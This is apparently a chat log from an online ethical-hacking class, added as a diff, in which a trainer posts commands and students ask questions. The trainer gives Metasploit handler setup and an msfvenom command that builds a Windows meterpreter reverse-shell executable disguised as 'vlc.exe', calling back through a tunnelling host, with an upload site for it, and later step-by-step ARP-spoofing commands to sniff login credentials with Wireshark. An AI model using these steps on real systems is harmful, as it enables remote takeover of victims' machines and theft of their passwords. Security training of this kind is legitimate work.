@@ -1,0 +1,32 @@
+00:30:00	HS Trainer:	sudo msfconsole
+00:30:37	HS Trainer:	use exploit/multi/handler
+00:31:39	HS Trainer:	set payload windows/x64/meterpreter/reverse_tcp
+00:33:30	HS Trainer:	sudo ifconfig lo
+00:33:39	HS Trainer:	set LHOST 127.0.0.1
+00:34:20	HS Trainer:	set LPORT 2222
+00:34:51	HS Trainer:	exploit
+00:40:36	HS Trainer:	sudo msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=localtonetip LPORT=localtonetport -f exe --platform windows -o vlc.exe
+00:42:07	HS Trainer:	ufile.io
+00:47:18	Prateeksha Hugar:	1
+01:10:46	sai karthik sastry guggilla:	sir we can save that scan
+01:11:09	sai karthik sastry guggilla:	k sir
+01:27:09	HS Trainer:	https://ghidra-sre.org/
+01:34:03	HS Trainer:	corelan.be
+02:01:38	HS Trainer:	https://www.nomoreransom.org/
+02:03:07	subhani shaik:	1
+02:03:10	Mohammed Misbahuddin:	1
+02:03:18	HS Trainer:	break for 10 minutes
+02:30:41	sai karthik sastry guggilla:	sir you told router but in the image it is gateway
+02:31:15	sai karthik sastry guggilla:	k sir
+02:54:06	HS Trainer:	Practical 1:Stealing http websites password using arp poisoning or man in the middle attack (MITM)TERMINAL 1:sudo suecho 1 > /proc/sys/net/ipv4/ip_forwardroute -narpspoof -t routerip targetipterminal 2:sudo suarpspoof -t targetip routeripThen open http://altoromutual.com website from target machine browser and visit signin page After that open wireshark in kali Linux and select eth0 interface and then startapply the filter http.request.method==POST and then press enter in target system enter username: jsmith & password: demo1234to see result in wireshark right click -> Follow -> Http streamto see result
+02:54:15	sai karthik sastry guggilla:	sir what if ip forwarding is off mode
+02:55:45	Raghuveer Reddy:	Please guide the steps  in starting wireshark
+02:56:33	sai karthik sastry guggilla:	k sir
+02:56:57	sai karthik sastry guggilla:	yes
+02:58:31	subhani shaik:	Can we attack https site as well.?
+02:58:46	sai karthik sastry guggilla:	for this we use nat or bridge adopter
+02:59:53	subhani shaik:	Thank you sir
+03:00:02	sai karthik sastry guggilla:	k sir
+03:00:15	subhani shaik:	Then, Can we take any http site?
+03:00:48	subhani shaik:	Got it sir.
+03:09:01	HS Trainer:	42250 (exploit-db.com)
